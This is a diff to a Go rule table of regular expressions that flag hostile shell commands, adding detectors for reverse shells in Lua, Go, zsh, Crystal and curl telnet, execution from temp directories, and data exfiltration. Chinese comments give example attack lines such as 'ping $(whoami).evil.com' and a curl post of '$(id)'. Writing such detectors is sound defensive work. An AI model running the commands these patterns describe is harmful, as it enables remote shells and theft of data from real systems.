@@ -22,10 +22,16 @@ var rules = []rule{
 	{"rev.fd", re(`(?:>&|0<|2>&)\s*/dev/(?:tcp|udp)`), 8},
 	{"rev.awk", re(`(?i)awk\s+'[^']*(?:system|inet|/inet/)`), 6},
 	{"rev.python", re(`(?i)python[23]?\s+-c\s+["'][^"']*(?:socket|subprocess|pty|os\.dup2)`), 8},
-	{"rev.perl", re(`(?i)perl\s+-e\s+["'][^"']*(?:socket|IO::Socket)`), 8},
+	{"rev.perl", re(`(?i)perl\b[^;\n]*\s-e\s+["'][^"']*(?:socket|IO::Socket)`), 8},
 	{"rev.php", re(`(?i)php\s+-r\s+["'][^"']*(?:fsockopen|exec|system|shell_exec)`), 8},
 	{"rev.ruby", re(`(?i)ruby\s+-r?socket\s+-e`), 7},
 	{"rev.xterm", re(`(?i)xterm\s+-display|xterm.*-e\s+(?:ba)?sh`), 6},
+	{"rev.rcat", re(`(?i)\brcat\s+connect\b`), 7},
+	{"rev.zsh_tcp", re(`(?i)\bztcp\b|zmodload\s+zsh/net/tcp`), 8},
+	{"rev.lua", re(`(?i)\blua[0-9.]*\s+-e\s+["'][^"']*(?:socket\.tcp|os\.execute|io\.popen)`), 8},
+	{"rev.crystal", re(`(?i)\bcrystal\s+eval\s+["'].{0,500}(?:Socket\.tcp|Process\.new)`), 8},
+	{"rev.golang", re(`(?i)net\.Dial\(["']tcp["'].{0,300}exec\.Command|exec\.Command\(["'][^"']*(?:sh|bash)["']\).{0,120}(?:Stdin|Stdout|Stderr)`), 8},
+	{"rev.curl_telnet", re(`(?i)curl\s+[^;&\n]*telnet://[^;&\n]*\|[^;&\n]*(?:ba)?sh|curl\s+-N?s\s+telnet://`), 8},
 
 	// ====== 下载并执行 ======
 	{"dl.pipe.sh", re(`(?i)(?:curl|wget|fetch|lwp-download|GET)\b[^|;&\n]*\|\s*(?:ba|z|k)?sh\b`), 8},
@@ -38,7 +44,7 @@ var rules = []rule{
 	{"op.shadow", re(`/etc/(?:passwd|shadow|sudoers|crontab)|authorized_keys`), 6},
 	{"op.suid", re(`chmod\s+(?:u\+s|[0-7]*[467][0-7]{3})\b`), 6},
 	{"op.chmod777", re(`chmod\s+(?:777|a\+rwx|\+x)\b`), 4},
-	{"op.useradd", re(`\b(?:useradd|adduser|usermod|passwd\b|chpasswd)\b`), 5},
+	{"op.useradd", re(`(?:^|[\s;&|])(?:useradd|adduser|usermod|passwd|chpasswd)\b`), 5},
 	{"op.iptables", re(`\biptables\s+-F|\biptables\s+-P\s+\w+\s+ACCEPT|\b(?:ufw|firewall-cmd)\s+(?:disable|off)`), 5},
 	{"op.service", re(`\b(?:systemctl|service)\s+(?:stop|disable|mask)\b|\bkillall\b|\bpkill\b`), 4},
 	{"op.disk", re(`\b(?:dd\s+if|mkfs\.|fdisk|shred|wipefs|>\s*/dev/sd[a-z])`), 7},
@@ -49,6 +55,14 @@ var rules = []rule{
 	{"op.chattr", re(`\bchattr\s+[+-]?i`), 5},
 	{"op.mount", re(`\bmount\s+(?:-o\s+remount|/dev/)`), 4},
 	{"op.insmod", re(`\b(?:insmod|modprobe|rmmod|sysctl\s+-w)\b`), 6},
+	// 执行临时目录中的文件（下载落地后运行的经典链：chmod +x /tmp/x && /tmp/x）
+	{"op.tmpexec", re(`(?:^|[;&|]\s*)(?:\.?/)?(?:tmp|var/tmp|dev/shm)/[^\s|;&]+`), 4},
+
+	// ====== 数据外带 ======
+	// ping/dig/nslookup/curl 中夹带命令替换：ping $(whoami).evil.com
+	{"exfil.cmdsub", re(`(?i)\b(?:ping|nslookup|dig|host|traceroute|curl|wget)\b[^|;&\n]*(?:\$\(|` + "`[^`]*`" + `)`), 5},
+	// curl/wget -d 提交命令输出：curl http://x -d "$(id)"
+	{"exfil.post", re(`(?i)\b(?:curl|wget)\b[^\n]*\s-(?:d|-data\w*)\s+[^\n]*\$\(`), 4},
 
 	// ====== 信息探测（低权重）======
 	{"recon.id", re(`\b(?:whoami|id|hostname|uname|ifconfig|ip\s+addr|netstat|ss\s+-|ps\s+aux|w\b|last\b|env\b|printenv|pwd\b|lscpu|free\b|df\s+-h|arp\b|route\b|cat\s+/proc/version|lsb_release)\b`), 2},
